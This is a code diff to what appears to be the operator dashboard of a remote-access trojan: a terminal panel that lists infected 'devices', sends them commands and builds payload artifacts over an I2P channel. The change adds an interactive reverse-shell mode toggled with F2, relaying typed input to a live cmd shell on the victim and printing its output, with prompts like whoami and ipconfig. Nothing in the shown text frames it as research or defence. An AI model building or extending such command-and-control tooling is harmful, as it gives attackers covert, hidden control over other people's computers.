@@ -3,9 +3,9 @@
 import blessed from 'blessed';
 
 import { getAllDevices } from '../server/database.js';
-import { sendCommand } from '../server/server.js';
+import { sendCommand, openShell, sendShellInput, closeShell } from '../server/server.js';
 import { buildArtifact } from '../utils/builder.js';  // adjust path if needed
-import { subscribe } from './outputBus.js';
+import { subscribe, subscribeShell } from './outputBus.js';
 import { attachLogger } from '../utils/logger.js';
 
 
@@ -40,6 +40,7 @@ export function startDashboard() {
 
   let devices = [];
   let activeUUID = null;
+  let shellMode = false;   // interactive reverse-shell mode
 
   let mainMenu = null;
   let table = null;
@@ -349,7 +350,7 @@ export function startDashboard() {
     mode = 'command';
     activeUUID = device.uuid;
 
-    status.setContent(' Type command | Enter = Send | ESC = Back | Q = Quit ');
+    status.setContent(' Type cmd + Enter = Send | F2 = Interactive Shell | ESC = Back | Q = Quit ');
 
     infoBox = blessed.box({
       parent: screen,
@@ -410,15 +411,27 @@ export function startDashboard() {
         return;
       }
 
-      outputBox.add(`{cyan-fg}→ ${cmd}{/cyan-fg}`);
+      if (shellMode) {
+        // Interactive reverse-shell mode: the line goes to the live shell.
+        outputBox.add('{cyan-fg}[sh]→ ' + cmd + '{/cyan-fg}');
 
-      const ok = sendCommand(activeUUID, cmd, 'cmd');
+        const ok = sendShellInput(activeUUID, cmd);
 
-      if (!ok) {
-        outputBox.add('{red-fg}× Device appears to be offline{/red-fg}');
-        status.setContent(' Device Offline | ESC Back | Q Quit ');
+        if (!ok) {
+          outputBox.add('{red-fg}× Shell session lost (F2 to retry){/red-fg}');
+          shellMode = false;
+        }
       } else {
-        status.setContent(' Command sent | Type next... | ESC Back | Q Quit ');
+        outputBox.add(`{cyan-fg}→ ${cmd}{/cyan-fg}`);
+
+        const ok = sendCommand(activeUUID, cmd, 'cmd');
+
+        if (!ok) {
+          outputBox.add('{red-fg}× Device appears to be offline{/red-fg}');
+          status.setContent(' Device Offline | ESC Back | Q Quit ');
+        } else {
+          status.setContent(' Command sent | F2 = Shell | ESC Back | Q Quit ');
+        }
       }
 
       inputBox.clearValue();
@@ -430,6 +443,7 @@ export function startDashboard() {
     // Initial help text
     outputBox.add('{gray-fg}Connected to device. Type commands and press Enter.{/gray-fg}');
     outputBox.add('{gray-fg}Examples: dir, whoami, ipconfig, powershell ...{/gray-fg}');
+    outputBox.add('{gray-fg}F2 = open/close an interactive reverse shell (cmd).{/gray-fg}');
     outputBox.add('');
 
     screen.render();
@@ -458,10 +472,64 @@ export function startDashboard() {
     screen.render();
   });
 
+  /* Interactive reverse-shell events (over the same I2P channel). */
+
+  subscribeShell((uuid, payload) => {
+    if (uuid !== activeUUID) return;
+    if (!outputBox) return;
+
+    if (payload.opened) {
+      outputBox.add('{green-fg}[shell] session ready (' + (payload.shell || 'cmd') + '){/green-fg}');
+    } else if (payload.exit) {
+      outputBox.add('{yellow-fg}[shell] session ended (' + payload.code + '){/yellow-fg}');
+      if (shellMode) {
+        shellMode = false;
+        status.setContent(' Command mode | F2 = Interactive Shell | ESC Back | Q Quit ');
+      }
+    } else if (payload.error) {
+      outputBox.add('{red-fg}[shell] error: ' + payload.error + '{/red-fg}');
+    } else if (payload.channel === 'err') {
+      outputBox.add('{red-fg}[sh][ERR] ' + payload.data + '{/red-fg}');
+    } else if (typeof payload.data === 'string') {
+      outputBox.add('{gray-fg}[sh] {/gray-fg}' + payload.data.replace(/\n$/, ''));
+    }
+
+    outputBox.setScrollPerc(100);
+    screen.render();
+  });
+
 
   /* ============================
      HELPERS
   ============================ */
+
+  function toggleShell() {
+    if (!activeUUID || !outputBox) return;
+
+    if (shellMode) {
+      closeShell(activeUUID);
+      shellMode = false;
+      outputBox.add('{yellow-fg}[shell] session closing (F2 to reopen){/yellow-fg}');
+      status.setContent(' Command mode | F2 = Interactive Shell | ESC Back | Q Quit ');
+    } else {
+      const ok = openShell(activeUUID, 'cmd');
+
+      if (!ok) {
+        outputBox.add('{red-fg}× Device offline - cannot start shell{/red-fg}');
+        status.setContent(' Device Offline | ESC Back | Q Quit ');
+      } else {
+        shellMode = true;
+        outputBox.add('{green-fg}[shell] interactive session requested... (F2 to close){/green-fg}');
+        status.setContent(' SHELL MODE | type + Enter = send to shell | F2 close | ESC Back ');
+      }
+    }
+
+    if (inputBox) {
+      inputBox.focus();
+      inputBox.clearValue();
+    }
+    screen.render();
+  }
 
   function clearUI() {
     if (mainMenu) mainMenu.destroy();
@@ -494,8 +562,17 @@ export function startDashboard() {
       quit();
     }
 
+    if (key.name === 'f2' && mode === 'command' && activeUUID) {
+      toggleShell();
+      return;
+    }
+
     if (key.name === 'escape') {
       if (mode === 'command') {
+        if (shellMode) {
+          closeShell(activeUUID);
+          shellMode = false;
+        }
         showDeviceList();
       }
       else if (mode === 'list' || mode === 'placeholder' || mode === 'build') {
